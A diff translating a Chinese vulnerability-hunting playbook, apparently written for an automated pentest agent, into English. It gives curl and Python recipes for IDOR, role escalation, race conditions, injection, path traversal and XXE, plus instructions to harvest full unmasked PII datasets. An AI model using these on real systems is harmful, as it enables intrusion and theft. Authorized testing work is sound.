@@ -1,76 +1,76 @@
-# Vuln Hunting 参考
+# Vuln Hunting Reference
 
-SKILL.md 的展开版。每节给：检查清单 → 具体手法 → 证据形态。
+The expanded version of SKILL.md. Each section gives: checklist → concrete techniques → evidence shape.
 
 ---
 
-## 通用准备：画出「状态与角色图」
+## General Preparation: Draw the "State and Role Map"
 
-挖任何功能前，先把这张图画出来（写在脚本注释或 fact 的 detail 里）。**跳过这步就是盲打**。
+Before digging into any feature, draw this map first (write it in the script comments or in the fact detail). **Skipping this step means blind shooting**.
 
 ```
-功能：<功能名，如「修改资料」>
-├─ 角色
-│   ├─ 匿名（无认证）
-│   ├─ 普通用户（自己账号 A）
-│   └─ 管理员（自己账号 B）
-├─ 状态
-│   ├─ 初始 / 待审核 / 已发布 / 已下架
+Feature: <feature name, e.g. "edit the profile">
+├─ Roles
+│   ├─ anonymous (no authentication)
+│   ├─ regular user (your own account A)
+│   └─ administrator (your own account B)
+├─ States
+│   ├─ initial / pending review / published / taken down
 │   └─ …
-├─ 步骤
-│   ├─ S1 上传
-│   ├─ S2 提交
-│   ├─ S3 审核
-│   └─ S4 发布
-└─ 参数（每个标出：是否前端可见 / 是否前端可控 / 是否后端校验）
-   ├─ userId   ← 出现在 URL/Body，前端可见，可控
-   ├─ role     ← **只出现在请求体、界面里没有** ← 重点
-   └─ price    ← 前端算出来的 ← 重点
+├─ Steps
+│   ├─ S1 upload
+│   ├─ S2 submit
+│   ├─ S3 review
+│   └─ S4 publish
+└─ Parameters (for each one mark: visible on the front end / controllable on the front end / validated by the back end)
+   ├─ userId   ← appears in URL/Body, visible on the front end, controllable
+   ├─ role     ← **only appears in the request body, not in the UI** ← key point
+   └─ price    ← computed on the front end ← key point
 ```
 
-**画完之后要问的三个问题**：
-1. 哪些参数**界面上看不到**但请求里有？（→ 维度 4）
-2. 哪些步骤**可以跳过**？（→ 维度 2）
-3. 有哪些状态**不该允许操作**？（→ 维度 3）
+**The three questions to ask after drawing it**:
+1. Which parameters are **not visible in the UI** but present in the request? (→ Dimension 4)
+2. Which steps **can be skipped**? (→ Dimension 2)
+3. Which states **should not allow the operation**? (→ Dimension 3)
 
 ---
 
-## 维度 1：对象换位（越权）
+## Dimension 1: Object Displacement (Unauthorized Access)
 
-### 检查清单
-- [ ] 每一个带 ID 的参数（路径/body/query）
-- [ ] 每一个标识身份/角色的字段（`uid` `user_id` `role` `is_admin` `dept_id` `tenant_id`）
-- [ ] 每一个「对象类型」标记（`type` `kind` `object`）
+### Checklist
+- [ ] Every parameter carrying an ID (path/body/query)
+- [ ] Every field that identifies the identity/role (`uid` `user_id` `role` `is_admin` `dept_id` `tenant_id`)
+- [ ] Every "object type" marker (`type` `kind` `object`)
 
-### 手法
+### Techniques
 
-**水平越权（自己的两个对象）**
+**Horizontal unauthorized access (two of your own objects)**
 ```bash
-# 先用账号 A 拿到自己的对象 id
+# First get your own object id with account A
 curl -s -H "Authorization: Bearer $TOKEN_A" "https://t/api/orders" | python3 -m json.tool | head -40
-# 再把 id 换成账号 A 的另一个对象
+# Then swap the id for another object of account A
 curl -s -H "Authorization: Bearer $TOKEN_A" "https://t/api/orders/OTHER_ID" | head -c 500
 ```
-成功标准：**返回了不属于该 token 的数据**（不是 403/404 空）。
+Success criterion: **data that does not belong to that token was returned** (not an empty 403/404).
 
-**垂直越权（改角色字段）**
+**Vertical unauthorized access (change the role field)**
 ```bash
-# 正常请求体里有 role 字段 → 改成 admin
+# The normal request body has a role field → change it to admin
 curl -s -X PUT "https://t/api/user/profile" -H "Authorization: Bearer $TOKEN_LOW" \
   -H 'Content-Type: application/json' \
   -d '{"nickname":"x","role":"admin","is_admin":true,"is_vip":1}' | head -c 500
 ```
-**关键**：要拿到**正常的请求体**才能知道有哪些字段 → 先抓基线流量（`traffic_search`）。
+**Key point**: you need the **normal request body** to know which fields exist → capture the baseline traffic first (`traffic_search`).
 
-**认证缺失**
+**Missing authentication**
 ```bash
-# 完全去掉认证头
+# Remove the auth header entirely
 curl -s "https://t/api/user/info" | head -c 300
-# 用无效 token
+# Use an invalid token
 curl -s -H "Authorization: Bearer invalid" "https://t/api/user/info" | head -c 300
 ```
 
-**类型混淆**
+**Type confusion**
 ```bash
 for v in 0 -1 999999999 abc null [] ""; do
   echo "--- $v ---"
@@ -78,86 +78,86 @@ for v in 0 -1 999999999 abc null [] ""; do
 done
 ```
 
-### 证据形态
+### Evidence Shape
 ```
-账号 A（uid=1001，普通用户）携带自己的 token，
-GET /api/orders/2002（2002 属于账号 A 的另一个对象）返回了完整订单数据，
-而同接口请求账号 B 的对象 3003 返回 403。
-→ 水平越权，边界仅按对象归属校验、未校验与 token 的绑定关系
+Account A (uid=1001, regular user) uses its own token,
+GET /api/orders/2002 (2002 belongs to another object of account A) returned the complete order data,
+while the same interface returns 403 for account B's object 3003.
+→ Horizontal unauthorized access: the boundary only validates the object ownership, it does not validate the binding with the token
 ```
-记录：A/B 两个 uid、两个对象 id、两次请求的响应差异。
+Record: the two uids A/B, the two object ids, and the response differences of the two requests.
 
 ---
 
-## 维度 2：流程拆解（跳过步骤 / 直接调后续接口）
+## Dimension 2: Process Decomposition (Skip Steps / Call the Follow-up Interface Directly)
 
-### 检查清单
-- [ ] 从基线流量里挑出**同一个功能的多个接口**
-- [ ] 按请求顺序排出步骤 S1→S2→S3
-- [ ] 找出哪些 S 步骤是「提交后由服务端自动做」的
+### Checklist
+- [ ] Pick out **multiple interfaces of the same feature** from the baseline traffic
+- [ ] Sort the steps S1→S2→S3 by request order
+- [ ] Find out which S steps are "done automatically by the server after the submission"
 
-### 手法
+### Techniques
 
-**直接调末步**
+**Call the last step directly**
 ```bash
-# 从流量里看到：S1 POST /upload → S2 POST /order → S3 POST /order/confirm
-# 只调 S3：
+# Seen in the traffic: S1 POST /upload → S2 POST /order → S3 POST /order/confirm
+# Call only S3:
 curl -s -X POST "https://t/api/order/confirm" -H "Authorization: Bearer $TOKEN" \
   -H 'Content-Type: application/json' -d '{"orderId":1001}' | head -c 400
 ```
 
-**跳过校验**（注册/验证/支付/审核/风控）
+**Skip the validation** (registration/verification/payment/review/risk control)
 ```bash
-# 注册流程要邮箱验证码 → 直接调「设置密码」那一步
+# The registration flow requires an email verification code → call the "set password" step directly
 curl -s -X POST "https://t/api/user/set-password" -H 'Content-Type: application/json' \
   -d '{"email":"a@b.c","password":"x"}' | head -c 400
 ```
 
-**重放（幂等性）**
+**Replay (idempotency)**
 ```bash
-# 同一请求发两次，看是否重复扣款/重复发货/重复发券
-# 响应存到本意图工作目录（平台规约：中间产物不落 /tmp）
+# Send the same request twice, see whether it charges/ships/issues a coupon twice
+# Save the responses to this intent's working directory (platform rule: intermediate artifacts do not go to /tmp)
 curl -s -i -X POST "https://t/api/coupon/redeem" -H "Authorization: Bearer $TOKEN" \
   -H 'Content-Type: application/json' -d '{"couponId":9}' > redeem1.txt
 sleep 1
 curl -s -i -X POST "https://t/api/coupon/redeem" -H "Authorization: Bearer $TOKEN" \
   -H 'Content-Type: application/json' -d '{"couponId":9}' > redeem2.txt
 ```
-再调 `diff_responses`（`file_a=redeem1.txt`、`file_b=redeem2.txt`）：
-**无结构性差异 = 幂等**；有值差异（尤其数量/余额/状态类字段）= **重复生效**。
-不要用 `diff` 逐字节比——响应里的时间戳/requestId 每次都不同，会误判成"两次不同"。
+Then call `diff_responses` (`file_a=redeem1.txt`, `file_b=redeem2.txt`):
+**no structural difference = idempotent**; a value difference (especially on quantity/balance/status-like fields) = **it took effect twice**.
+Do not use `diff` to compare byte by byte — the timestamp/requestId in the response differ every time, which would be misjudged as "the two are different".
 
-### 证据形态
+### Evidence Shape
 ```
-正常流程：POST /api/order（返回 orderId=1001，status=pending）
-→ POST /api/order/confirm（返回 success）
-绕过：未创建订单，直接 POST /api/order/confirm {"orderId":1001} → 返回 success
-→ 后端未校验订单存在性与归属，前置状态检查缺失
+Normal flow: POST /api/order (returns orderId=1001, status=pending)
+→ POST /api/order/confirm (returns success)
+Bypass: no order was created, directly POST /api/order/confirm {"orderId":1001} → returns success
+→ The back end does not validate the existence and the ownership of the order, the prerequisite state check is missing
 ```
 
 ---
 
-## 维度 3：状态机（非法转移 / 竞态）
+## Dimension 3: State Machine (Illegal Transition / Race Condition)
 
-### 检查清单
-- [ ] 目标对象有没有生命周期（状态字段）
-- [ ] 每个状态允许哪些操作
-- [ ] 操作之间有没有「前置状态」校验
+### Checklist
+- [ ] Whether the target object has a lifecycle (a state field)
+- [ ] Which operations each state allows
+- [ ] Whether there is a "prerequisite state" validation between the operations
 
-### 手法
+### Techniques
 
-**非法状态转移**
+**Illegal state transition**
 ```bash
-# 状态机：pending → paid → shipped → done
-# 未支付就确认收货
+# State machine: pending → paid → shipped → done
+# Confirm the receipt without payment
 curl -s -X POST "https://t/api/order/1001/confirm-receipt" -H "Authorization: Bearer $TOKEN" | head -c 400
-# 已完成的订单再取消
+# Cancel an already completed order
 curl -s -X POST "https://t/api/order/1001/cancel" -H "Authorization: Bearer $TOKEN" | head -c 400
 ```
 
-**竞态（2~5 并发，小规模）**
+**Race condition (2~5 concurrent, small scale)**
 ```python
-# 竞态验证脚本（写到本意图工作目录）
+# Race condition verification script (write it into this intent's working directory)
 import concurrent.futures, requests, json, sys
 URL = "https://t/api/coupon/redeem"
 TOK = sys.argv[1] if len(sys.argv) > 1 else ""
@@ -169,34 +169,34 @@ with concurrent.futures.ThreadPoolExecutor(max_workers=5) as ex:
     for i, code, body in ex.map(hit, range(5)):
         print(i, code, body)
 ```
-**看什么**：多个请求里**是否都返回 success**（= 无唯一性约束/无锁）。
-**先排除**：目标有唯一索引（DB 里看）或有幂等键 → 这种竞态多半不可利用，换方向。
+**What to look at**: whether **all of the requests return success** (= no uniqueness constraint/no lock).
+**Rule out first**: the target has a unique index (look in the DB) or an idempotency key → this kind of race is usually not exploitable, change direction.
 
-**TOCTOU**（检查后使用）：先查余额/权限，再执行，中间状态被改。
+**TOCTOU** (time-of-check to time-of-use): first query the balance/permission, then execute, the state in between gets changed.
 
-### 证据形态
+### Evidence Shape
 ```
-对 POST /api/coupon/redeem {"couponId":9} 同时发起 5 个请求，
-返回体里 5 条全部为 {"success":true}，而优惠券券面额为 100 元。
-单发一次时后端会校验该券是否已核销 → 说明校验与写入之间无原子性（无唯一约束、无锁），
-5 个请求全部核销成功 → 超额核销。
+Fire 5 concurrent requests at POST /api/coupon/redeem {"couponId":9},
+all 5 response bodies are {"success":true}, while the coupon value is 100 yuan.
+When a single request is sent the back end validates whether the coupon was already redeemed → this shows there is no atomicity between the validation and the write (no unique constraint, no lock),
+all 5 requests were redeemed successfully → over-redemption.
 ```
 
 ---
 
-## 维度 4：数据边界（信任边界 / 注入 / 二阶注入）
+## Dimension 4: Data Boundaries (Trust Boundary / Injection / Second-Order Injection)
 
-### 检查清单
-- [ ] 每个请求参数的**来源**：URL？Body？Header？Cookie？
-- [ ] 哪些参数在**前端 JS 里被赋值**（说明后端可能信任前端）
-- [ ] 哪些参数**界面上看不到**（隐藏参数）
-- [ ] 哪些数据会**存下来**（评论/昵称/文件/备注）→ 二阶注入候选
+### Checklist
+- [ ] The **source** of every request parameter: URL? Body? Header? Cookie?
+- [ ] Which parameters are **assigned in the front-end JS** (which suggests the back end may trust the front end)
+- [ ] Which parameters are **not visible in the UI** (hidden parameters)
+- [ ] Which data gets **stored** (comment/nickname/file/note) → second-order injection candidates
 
-### 手法
+### Techniques
 
-**隐藏参数探测**
+**Hidden parameter probing**
 ```bash
-# 从基线流量里拿到正常 body，再逐个加字段试
+# Get the normal body from the baseline traffic, then add the fields one by one
 for f in role is_admin is_vip level price status user_id uid group_id; do
   printf "%-10s " "$f"
   curl -s -o /dev/null -w "%{http_code} " -X POST "https://t/api/user/update" \
@@ -205,251 +205,251 @@ for f in role is_admin is_vip level price status user_id uid group_id; do
   echo
 done
 ```
-**判读**：某个字段返回 200 且**后续状态真的变了**才算（用另一个账号/接口确认）。
+**Interpretation**: a field only counts if it returns 200 and **the subsequent state really changes** (confirm with another account/interface).
 
-**注入点定位**
-- 找点优先级：报错信息 → 参数回显 → 布尔差异（`and 1=1` vs `and 1=2` 响应差异）→ 时间差异
-- **不要用** `; DROP TABLE` 之类破坏性 payload 验证（违反平台拦截规则且不可逆）
-- 用**无害**的差异型 payload 证明可控性
+**Locating the injection points**
+- Priority for finding them: error message → parameter echo → boolean difference (the response difference between `and 1=1` and `and 1=2`) → time difference
+- **Do not** verify with destructive payloads such as `; DROP TABLE` (it violates the platform interception rules and is irreversible)
+- Use **harmless** differential payloads to prove the controllability
 
-**二阶注入**
+**Second-order injection**
 ```bash
-# 1) 存：把 payload 当昵称/评论提交
+# 1) Store: submit the payload as a nickname/comment
 curl -s -X POST "https://t/api/comment" -H "Authorization: Bearer $TOKEN" \
   -H 'Content-Type: application/json' -d '{"content":"MARKER_TEST"}' | head -c 200
-# 2) 触发：找一个会把这条数据渲染/解析出来的地方（管理后台列表、导出、通知）
-#    → 观察 MARKER_TEST 是否被当成语法解析
+# 2) Trigger: find a place that renders/parses this data (the admin backend list, the export, the notification)
+#    → observe whether MARKER_TEST is parsed as syntax
 ```
 
-### 证据形态
+### Evidence Shape
 ```
-POST /api/user/update 请求体含 {"role":"user"}（界面上无此字段），
-提交 {"role":"admin"} 后返回 200，且用账号 A 重新登录后
-GET /api/user/info 返回 {"role":"admin"} —— 后端直接采信前端传入的角色字段。
+The POST /api/user/update request body contains {"role":"user"} (this field is not in the UI),
+after submitting {"role":"admin"} it returns 200, and after logging in again with account A
+GET /api/user/info returns {"role":"admin"} —— the back end directly trusts the role field passed from the front end.
 ```
 
 ---
 
-## 维度 5：资源假设
+## Dimension 5: Resource Assumptions
 
-### 检查清单
-- [ ] 有没有「只能存在一个」的资源（用户名、订单号、券码、邀请码）
-- [ ] 有没有「限额」（每日次数、额度、并发数、长度）
-- [ ] 有没有「有序」（审批、发布、上架）
-- [ ] 有没有「必须存在」的前置对象
+### Checklist
+- [ ] Whether there are resources of which "only one can exist" (username, order number, coupon code, invitation code)
+- [ ] Whether there are "quotas" (daily count, credit, concurrency, length)
+- [ ] Whether there is an "ordering" (approval, publishing, listing)
+- [ ] Whether there are prerequisite objects that "must exist"
 
-### 手法
+### Techniques
 
-**唯一性假设**
+**Uniqueness assumption**
 ```python
-# 并发注册同一用户名 / 核销同一券码 / 领取同一邀请码
-# 见维度 3 的并发脚本模板
+# Concurrently register the same username / redeem the same coupon code / claim the same invitation code
+# See the concurrency script template in dimension 3
 ```
 
-**限额绕过**
+**Quota bypass**
 ```bash
-# 单次 1 个 → 试批量
+# 1 per call → try a batch
 curl -s -X POST "https://t/api/claim" -H "Authorization: Bearer $TOKEN" \
   -H 'Content-Type: application/json' -d '{"count":100}' | head -c 300
-# 计数器在前端 → 试直接调领取接口（绕过前端计数）
+# The counter is on the front end → try calling the claim interface directly (bypassing the front-end counter)
 ```
 
-**长度/大小假设**
+**Length/size assumption**
 ```bash
-# 超长输入（1024/4096/65536）看是否截断后校验失效
+# Overlong input (1024/4096/65536), see whether the validation fails after the truncation
 python3 -c "print('A'*70000)" > payload.txt
-# 用文件传参：
+# Pass the parameter with a file:
 curl -s -X POST "https://t/api/profile" -H "Authorization: Bearer $TOKEN" \
   --data-urlencode "name@payload.txt" | head -c 300
 ```
 
-### 证据形态
+### Evidence Shape
 ```
-POST /api/claim {"count":1} 单次领取 1 张券；
-POST /api/claim {"count":100} 返回 200 且券包增加 100 张 ——
-后端未对单次领取数量做上限校验（限额假设不成立）。
+POST /api/claim {"count":1} claims 1 coupon;
+POST /api/claim {"count":100} returns 200 and the coupon wallet increases by 100 coupons ——
+the back end does not enforce an upper limit on the number claimed in one call (the quota assumption does not hold).
 ```
 
 ---
 
-## 维度 6：错误路径
+## Dimension 6: Error Paths
 
-### 检查清单
-- [ ] 每个接口的**非法输入**响应
-- [ ] 「不存在」与「无权限」的响应差异
-- [ ] 错误响应体里有没有敏感信息
+### Checklist
+- [ ] The response of every interface to **illegal input**
+- [ ] The response difference between "does not exist" and "no permission"
+- [ ] Whether the error response body contains sensitive information
 
-### 手法
+### Techniques
 
-**报错泄露**
+**Error message leaks**
 ```bash
-# 非法类型 / 非法格式 / 超长 / 特殊字符
+# Illegal type / illegal format / overlong / special characters
 for v in "1" "'" "\"" "<script>" "../../etc/passwd" "-1" "1e999" "null"; do
   echo "--- $v ---"
   curl -s "https://t/api/item/$v" | head -c 200; echo
 done
 ```
-**看什么**：堆栈trace、SQL片段、文件路径、内网地址、密钥片段、框架版本号。
+**What to look at**: stack traces, SQL fragments, file paths, internal addresses, key fragments, framework version numbers.
 
-**存在性枚举**
+**Existence enumeration**
 ```bash
-# 对比「不存在」与「存在但无权限」两种响应
-# 两个响应都存到本意图工作目录（平台规约：中间产物不落 /tmp）
-curl -s -i "https://t/api/user/999999" > user_999999.txt   # 不存在的
-curl -s -i "https://t/api/user/1001"  > user_1001.txt     # 别人的
+# Compare the two responses "does not exist" and "exists but no permission"
+# Save both responses to this intent's working directory (platform rule: intermediate artifacts do not go to /tmp)
+curl -s -i "https://t/api/user/999999" > user_999999.txt   # does not exist
+curl -s -i "https://t/api/user/1001"  > user_1001.txt     # someone else's
 ```
-再调 `diff_responses`（给 `file_a=user_999999.txt`、`file_b=user_1001.txt`）：
-**状态码不同或 JSON 键集合不同 → 可枚举**。工具会滤掉时间戳/trace id 这类噪声，
-只留真正的结构性差异。
-（工具的 `enumerable` 字段直接给这个判断，但**差异本身不是漏洞**——还要确认
-"存在但无权限"返回的内容里没泄露他人数据；那才是越权。）
+Then call `diff_responses` (give it `file_a=user_999999.txt`, `file_b=user_1001.txt`):
+**a different status code or a different JSON key set → enumerable**. The tool filters out noise such as timestamps/trace ids,
+it only keeps the real structural differences.
+(The tool's `enumerable` field gives this judgement directly, but **a difference is not a vulnerability by itself** — you still have to confirm
+that the content returned by "exists but no permission" does not leak someone else's data; only that is unauthorized access.)
 
-**失败放行**
+**Fail open**
 ```python
-# 让前置校验失败（如缺字段/错格式），看后续步骤是否仍被执行
-# 典型：上传接口校验文件类型失败，但文件已落盘
+# Make the prerequisite validation fail (e.g. a missing field/wrong format), see whether the later steps are still executed
+# Typical: the upload interface fails to validate the file type, but the file is already written to disk
 ```
 
-### 证据形态
+### Evidence Shape
 ```
-GET /api/item/abc（非数字 id）返回 500，响应体含
+GET /api/item/abc (a non-numeric id) returns 500, the response body contains
 "SQLSTATE[42S02]: Base table or view not found: 1146 Table 'app.users' doesn't exist"
-—— 报错未做统一处理，向外泄露表名与数据库类型。
+—— the error is not handled uniformly, it leaks the table name and the database type.
 ```
 
 ---
 
-## 维度 7：组合
+## Dimension 7: Combination
 
-### 检查清单
-- [ ] 「能改的数据」里有没有「决定权限/价格/状态的字段」
-- [ ] 「写进去」的内容会不会在「别处」被解析
-- [ ] 「上传」的文件会不会被「后端解析」
-- [ ] 「拿到的东西」（token/ticket/临时凭证）能不能用在别处
+### Checklist
+- [ ] Whether the "data you can modify" contains "fields that determine the permission/price/state"
+- [ ] Whether the content you "write in" gets parsed "somewhere else"
+- [ ] Whether the "uploaded" file gets "parsed by the back end"
+- [ ] Whether what you "obtained" (token/ticket/temporary credential) can be used elsewhere
 
-### 手法
+### Techniques
 
-**提权链**
+**Privilege escalation chain**
 ```bash
-# 1) 低权账号能改的字段里有没有能影响权限的
+# 1) Whether the fields a low-privilege account can modify include one that affects the permissions
 curl -s -X PUT "https://t/api/user/profile" -H "Authorization: Bearer $TOKEN_LOW" \
   -H 'Content-Type: application/json' -d '{"dept_id":1,"is_manager":true}' | head -c 300
-# 2) 重新登录拿新权限，再看能不能访问管理接口
+# 2) Log in again to get the new permissions, then see whether the admin interface is reachable
 curl -s -H "Authorization: Bearer $TOKEN_NEW" "https://t/api/admin/users" | head -c 300
 ```
 
-**上传 + 解析**
+**Upload + parsing**
 ```bash
-# 上传后后端会不会解析？试 SVG（内含 XXE）/ 压缩包（Zip Slip）/ 图片（ImageTragick）
-# 名字带 ../ 观察是否落到意外路径
+# After the upload, does the back end parse it? Try an SVG (contains XXE) / an archive (Zip Slip) / an image (ImageTragick)
+# Use a name with ../ and observe whether it lands on an unexpected path
 curl -s -F "file=@payload.svg" "https://t/api/upload" -H "Authorization: Bearer $TOKEN" | head -c 300
 ```
 
-**缓存投毒**
+**Cache poisoning**
 ```bash
-# 改内容后，另一个身份/无痕窗口看到的还是旧内容？
-# 观察响应头里的 cache 指令：X-Cache / Cache-Control / Age
+# After changing the content, does another identity/incognito window still see the old content?
+# Observe the cache directives in the response headers: X-Cache / Cache-Control / Age
 curl -s -D - -o /dev/null "https://t/api/news/1" | grep -iE "cache|age|etag"
 ```
 
-### 证据形态
+### Evidence Shape
 ```
-上传接口接受 SVG 并原样存储（响应体返回可访问 URL /uploads/xxx.svg）；
-该 SVG 内含 <!ENTITY xxe SYSTEM "file:///etc/passwd">，
-管理员在后台「查看上传」页渲染该文件时触发实体解析。
-（验证只用无害实体，不读真实密钥文件。）
-```
-
----
-
-## 证据记录模板（写回时照此组织）
-
-**finding（已确认）**：
-```
-【行为】正常请求 vs 异常请求 的具体差异
-【前提】账号 A（uid=?，角色=?）/ 对象 id=? / 并发数=?
-【复现】完整可复现步骤（命令 + 关键参数）
-【影响】成功后发生了什么（读了谁的数据 / 多了几张券 / 覆盖了谁的配置）
-【反证】换身份/换参数顺序/换客户端后仍成立
-【无害性】证明过程未造成破坏
-```
-
-**fact（未确认）**：
-```
-【嫌疑点】哪个接口的哪个行为可疑
-【现象】观察到什么（报错差异/状态码差异/响应长度差异）
-【为何未确认】缺什么条件（需要一个 X 账号 / 某参数没找到 / 竞态未复现）
-【下一步】规划者可以派什么意图来确认
+The upload interface accepts an SVG and stores it as is (the response body returns the accessible URL /uploads/xxx.svg);
+that SVG contains <!ENTITY xxe SYSTEM "file:///etc/passwd">,
+and when the administrator renders the file on the backend "view uploads" page, the entity parsing is triggered.
+(The verification only uses a harmless entity, it does not read real key files.)
 ```
 
 ---
 
-## 维度 8：数据面最大化（非破坏取数，v0.4.34）
+## Evidence Record Template (Organize the Write-Back This Way)
 
-适用于**已确认未授权/越权可读数据**的端点（典型：测试控制器、网关白名单漏配、免鉴权
-列表/导出接口）。目标不是"能读到一条"，而是**在不破坏业务的前提下，把影响力证明到
-最大**——官方核验看的是记录规模、字段敏感度和跨子系统覆盖面。
+**finding (confirmed)**:
+```
+【Behavior】the concrete difference between the normal request and the anomalous request
+【Preconditions】account A (uid=?, role=?) / object id=? / concurrency=?
+【Reproduction】the complete reproducible steps (command + key parameters)
+【Impact】what happened after the success (whose data was read / how many extra coupons / whose configuration was overwritten)
+【Counter-evidence】it still holds after changing the identity/parameter order/client
+【Harmlessness】proof that the process caused no damage
+```
 
-### 检查清单
+**fact (unconfirmed)**:
+```
+【Suspect point】which behavior of which interface is suspicious
+【Symptom】what was observed (error difference/status code difference/response length difference)
+【Why unconfirmed】what condition is missing (an X account is needed / a parameter was not found / the race was not reproduced)
+【Next step】what intent the planner can dispatch to confirm it
+```
 
-1. **同前缀兄弟端点**：同一控制器/前缀下的只读端点逐个探活（列表 list/page、查询
-   query/find/get、导出 export/download/excel/pdf、统计 stat/count、字典 dict/type）。
-   探活与取数分离：先空体/最小参数看状态码与响应形状，再补参数取全量。
-2. **参数面**：分页（page/pageNo/pageSize/size/limit/offset）、时间窗（startDate/
-   endDate/beginTime/endTime）、状态与筛选（status/type/orgId/deptId/keyword）。
-   换参数对比条数变化，找到真正的全量口径（很多接口默认只回第一页/最近一天）。
-3. **数据边界**：单请求条数上限、最大分页深度、是否支持全量导出；跨子系统（同一网关
-   后的其他服务前缀）是否有同样漏配。
-4. **副作用端点**：sendMsg/notify/push、clear-cache/refresh、delete/remove/cancel、
-   pay/refund/confirm、update/edit/save、export-async 等**只验证存在性，不执行**；
-   报告写"具备 X 能力面，未执行以保持业务不破坏"。
-5. **取数纪律**：只读（GET/POST 查询语义）；分页/批量之间 sleep 0.3–1s；单次响应过大
-   时落盘不要反复重下；全量数据存本意图工作目录，关键样本 `save_evidence` 登记
-   （**明文保真，不打码不脱敏**——第一方递交官方核验）。
-6. **证明结构**：记录条数 + 字段清单（哪些 PII/财务/凭据字段）+ 时间覆盖范围 +
-   跨系统/跨接口覆盖 + 基线对照（同服务真实业务接口 401 而该端点 200）。
+---
 
-### 反模式
+## Dimension 8: Maximize the Data Surface (Non-Destructive Data Collection, v0.4.34)
 
-- 只取 1 条就报"未授权访问"（影响证明弱，评级上不去）。
-- 用默认参数取一页就当"全量"（先确认默认页大小与总条数字段）。
-- 对导出/查询类接口用写操作"测试"（破坏业务，红线）。
-- 拿到数据后不落盘、只把前几条贴进 evidence（无法证明规模）。
+Applies to the endpoints where **unauthorized access / unauthorized read of data has already been confirmed** (typical: test
+controllers, a misconfigured gateway whitelist, list/export interfaces without authentication). The goal is not "being able to
+read one record" but **proving the impact as large as possible without breaking the business** — the official verification looks at the record scale, the field sensitivity, and the cross-subsystem coverage.
 
-## 维度 9：同族迁移（variant hunting，v0.4.35）
+### Checklist
 
-确认一个漏洞后，最高效的下一步不是换新目标，而是**把同一机理复制到同族资产**——
-这是人类研究者最常用的"一破全破"杠杆。sapper-v2 的证据是：同族情报广播能让一个
-突破口在 30 秒内变成多条并行的验证线。
+1. **Sibling endpoints with the same prefix**: probe the read-only endpoints under the same controller/prefix one by one (list
+   list/page, query query/find/get, export export/download/excel/pdf, statistics stat/count, dictionary dict/type); separate the
+   probing from the data collection — first look at the status code and the response shape, then get the full set.
+2. **Parameter surface**: pagination (page/pageNo/pageSize/size/limit/offset), time windows (startDate/endDate/beginTime/
+   endTime), state and filters (status/type/orgId/deptId/keyword); change the parameters, compare the number of records, and
+   find the real "full set" definition (many interfaces return only the first page/the most recent day by default).
+3. **Data boundaries**: the per-request record limit, the maximum pagination depth, whether a full export is supported; whether
+   the same misconfiguration exists across subsystems (the other service prefixes behind the same gateway).
+4. **Side-effect endpoints**: sendMsg/notify/push, clear-cache/refresh, delete/remove/cancel, pay/refund/confirm,
+   update/edit/save, export-async and the like — **only verify the existence, do not execute them**; the report states
+   "has the capability surface of X, not executed to keep the business intact".
+5. **Data collection discipline**: read-only only (GET/POST with query semantics); sleep 0.3–1s between pages/batches; when a
+   single response is too large, write it to disk instead of downloading it again and again; store the full data in this
+   intent's working directory, register the key samples with `save_evidence` (**keep the plaintext verbatim, no masking and no desensitization** — it is submitted by the first party to the official verification).
+6. **Structure of the proof**: the number of records + the field inventory (which PII/financial/credential fields) + the time
+   coverage range + the cross-system/cross-interface coverage + a baseline comparison (the real business interface of the same service returns 401 while this endpoint returns 200).
 
-### 检查清单
+### Anti-Patterns
 
-1. **同产品/同版本/同框架**：确认指纹（footer/JS/header/报错页/版本号），在**任务
-   范围内**全量搜同款组件——同 CMS 的其他站点、同网关后的兄弟微服务（mib-*）、
-   同测试控制器前缀、同中间件（Nacos/Druid/Actuator/MinIO/Redis）。
-2. **同资产族**：同一根域名/ICP/子域批次的站点；同 IP 段内同端口同 banner 的服务；
-   同一套 SSO/网关下的不同业务系统。
-3. **同机理变体**：未授权读 → 兄弟只读端点/导出接口；IDOR → 相邻对象 id/批量接口；
-   登录绕过 → 同产品的其他登录入口；上传 → 同框架的其他上传点。
-4. **复用线索**：把已确认的 PoC、路径、参数、凭据写进 variant 意图的 summary，
-   worker 直接拿去验证，不重新摸索。
-5. **边界**：variant 必须锚定 task_scope 内资产；跨域/跨客户资产一律不碰（授权红线）。
+- Taking only 1 record and then reporting "unauthorized access" (the impact proof is weak, the rating will not go up).
+- Treating one page fetched with the default parameters as the "full set" (first confirm the default page size and the total count field).
+- "Testing" the export/query interfaces with write operations (breaks the business, red line).
+- Not writing the obtained data to disk and only pasting the first few rows into evidence (the scale cannot be proven).
 
-### 反模式
+## Dimension 9: Same-Family Migration (variant hunting, v0.4.35)
 
-- 确认一个漏洞就换新目标（浪费已建立的指纹与路径认知）。
-- 只搜同域名不搜同产品（同 CMS 的其他客户站点往往同样脆弱，但**必须在本任务授权
-  范围内**）。
-- variant 意图不写清"验证什么同款机理"，worker 只能重新盲搜。
+After confirming a vulnerability, the most efficient next step is not to switch to a new target but to **copy the same
+mechanism to the assets of the same family** — this is the "break one, break them all" lever that human researchers use the
+most. The evidence from sapper-v2 is: a same-family intelligence broadcast can turn one breakthrough into several parallel verification lines within 30 seconds.
 
-## 平台工具速查
+### Checklist
 
-| 场景 | 用法 |
+1. **Same product/same version/same framework**: confirm the fingerprint (footer/JS/header/error page/version number), and
+   search **within the task scope** for the same component everywhere — the other sites of the same CMS, the sibling
+   microservices behind the same gateway (mib-*), the same test controller prefix, the same middleware (Nacos/Druid/Actuator/MinIO/Redis).
+2. **Same asset family**: the sites of the same root domain/ICP/subdomain batch; the services in the same IP range with the
+   same port and the same banner; the different business systems under the same SSO/gateway.
+3. **Same-mechanism variants**: unauthorized read → the sibling read-only endpoints/export interfaces; IDOR → the adjacent
+   object id/batch interfaces; login bypass → the other login entry points of the same product; upload → the other upload points of the same framework.
+4. **Reuse the leads**: write the confirmed PoC, paths, parameters, and credentials into the summary of the variant intent,
+   so that the worker can verify with them directly without re-exploring.
+5. **Boundary**: a variant must be anchored to the assets inside the task_scope; cross-domain/cross-customer assets are never touched (authorization red line).
+
+### Anti-Patterns
+
+- Switching to a new target as soon as one vulnerability is confirmed (wastes the fingerprint and path knowledge already built).
+- Searching only the same domain and not the same product (the other customer sites of the same CMS are often just as weak, but **they must be
+  within the authorized scope of this task**).
+- Not writing clearly in the variant intent "which same mechanism to verify", so the worker can only blindly search again.
+
+## Platform Tools Quick Reference
+
+| Scenario | Usage |
 |---|---|
-| 拿基线流量 | `traffic_search`（必须指定 host）→ `traffic_get(id)` 看原文 |
